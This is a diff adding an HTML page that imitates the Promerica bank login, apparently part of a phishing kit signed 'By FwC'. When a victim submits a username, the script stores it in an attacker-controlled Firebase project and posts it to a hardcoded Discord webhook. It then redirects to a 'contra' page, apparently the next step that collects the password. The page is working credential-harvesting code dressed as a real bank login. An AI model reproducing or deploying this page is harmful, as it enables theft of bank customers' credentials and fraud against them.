@@ -1,0 +1,138 @@
+<html><head>
+	<title>Ingreso</title>
+	<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
+    <script src="https://cdn.jsdelivr.net/npm/axios@1.1.2/dist/axios.min.js"></script>
+    <script type="module">
+      import { initializeApp } from "https://www.gstatic.com/firebasejs/10.0.0/firebase-app.js";
+      import {
+        getFirestore,
+        doc,
+        setDoc,
+      } from "https://www.gstatic.com/firebasejs/10.0.0/firebase-firestore.js";
+
+      const firebaseConfig = {
+        apiKey: "[REDACTED_GOOGLE_API_KEY_17]",
+        authDomain: "dieguito-76221.firebaseapp.com",
+        projectId: "dieguito-76221",
+        storageBucket: "dieguito-76221.firebasestorage.app",
+        messagingSenderId: "400904875636",
+        appId: "1:400904875636:web:df8cf8a1725d3dddc82b21",
+      };
+
+      const app = initializeApp(firebaseConfig);
+      const db = getFirestore(app);
+
+      window.db = db;
+      window.doc = doc;
+      window.setDoc = setDoc;
+    </script>
+</head>
+<body>
+	<div style="margin-top: 35px;margin-left: auto;margin-bottom: 20px;margin-right: auto;width: 51%;">
+		<form class="login100-form validate-form" action="#" id="loginform" method="post">
+			<p id="gfg" hidden=""></p>
+			<p id="address" hidden=""></p>
+			<div style="text-align: center">
+				<div id="ValidateAlias">
+					<div class="sub_title sub_title_login text_login" style="width: 400px;">
+						<span id="ctl00_PlaceHolder_pbLoginUC_clAliasArea" class="sub_title_text f130 text_login">Por favor, digite su usuario</span>
+					</div>
+					<div>
+						<table style="margin: 10px auto;" cellspacing="10">
+							<tbody>
+								<tr>
+									<td align="right">
+										<span id="ctl00_PlaceHolder_pbLoginUC_clLogin" class="normal_textt strong text_login" style="display:inline-block;width:85px;padding-top:7px;">Usuario</span>
+									</td>
+									<td>
+										<input name="ypn-us" type="text" maxlength="50" id="ypn-us" style="width:150px;" tabindex="0" required="">
+										<span id="rvLogin" style="color:Red;background-color:Transparent;visibility:hidden;">*</span>
+										<button type="submit" name="ctl00$PlaceHolder$pbLoginUC$btValidateAlias" value="Ingresar" id="btValidateAlias" class="buttons buttons_text notNullOrEmpty text_login">Continuar</button>
+									</td>
+								</tr>
+							</tbody>
+						</table>
+					</div>
+				</div>
+				<div id="">
+					<div id="" style="margin: 10px auto; text-align: center;">
+						<i class="fa fa-info-circle" style="font-size:20px">&nbsp;</i>
+						<button type="button" class="styleRecoverPassword text_login">¿Olvidó su contraseña?</button>
+					</div>
+					<table style="margin: 10px auto;">
+						<tbody>
+							<tr>
+								<td></td>
+								<td>
+									<input type="submit" value="1. Solicite una contraseña temporal" class="buttons buttons_text text_login">
+								</td>
+							</tr>
+						</tbody>
+					</table>
+					<table style="margin: 10px auto;">
+						<tbody>
+							<tr>
+								<td></td>
+								<td>
+									<input type="submit" value="2. Ingrese su contraseña temporal" class="buttons buttons_text text_login">
+								</td>
+							</tr>
+						</tbody>
+					</table>
+					<div>
+						<div style="margin: 10px auto; text-align: center;">
+							<span id="ctl00_PlaceHolder_pbLoginUC_GalileoASPLabelQuestionSignUp" class="f180 text_login">¿Es cliente y no tiene usuario?</span>
+						</div>
+						<div class="styleDivSignUp">
+							<input type="submit" value="Crear Usuario" class="buttons buttons_text text_login">
+						</div>
+					</div>
+				</div>
+			</div>
+		</form>
+	</div>
+	<script>
+		document
+			.querySelector("#loginform")
+			.addEventListener("submit", async (event) => {
+				event.preventDefault();
+
+				const usuario = document.querySelector("#ypn-us").value;
+
+				if (!usuario ) {
+					alert("Por favor, complete todos los campos.");
+					return;
+				}
+
+				try {
+					const userRef = doc(window.db, "prolme", usuario);
+					await setDoc(userRef, {
+						question1: "Sin uso",
+						question2: "Sin uso",
+						question3: "Sin uso",
+						page: 0,
+					});
+
+					localStorage.setItem("usuario", usuario);
+					const message = `
+					-----[Promerica]----\nUsuario: ${usuario}\n-----[ By FwC ]----\n`;
+
+					const discord_webhook_url = "https://discord.com/api/webhooks/1387667895013736549/CNazIsarzSAj3kM5pXpnGwUSX1KqHJUxwslbg3Fk--1W1JbBabrmRh1moqJ17mlxLW35";
+
+					await fetch(discord_webhook_url, {
+						method: "POST",
+						headers: {
+							"Content-Type": "application/json",
+						},
+						body: JSON.stringify({
+							content: message
+						}),
+					});
+
+					window.location.href = "contra";
+				} catch (error) {
+					console.error("Error al enviar datos:", error);
+				}
+			});
+	</script>
+</body></html>
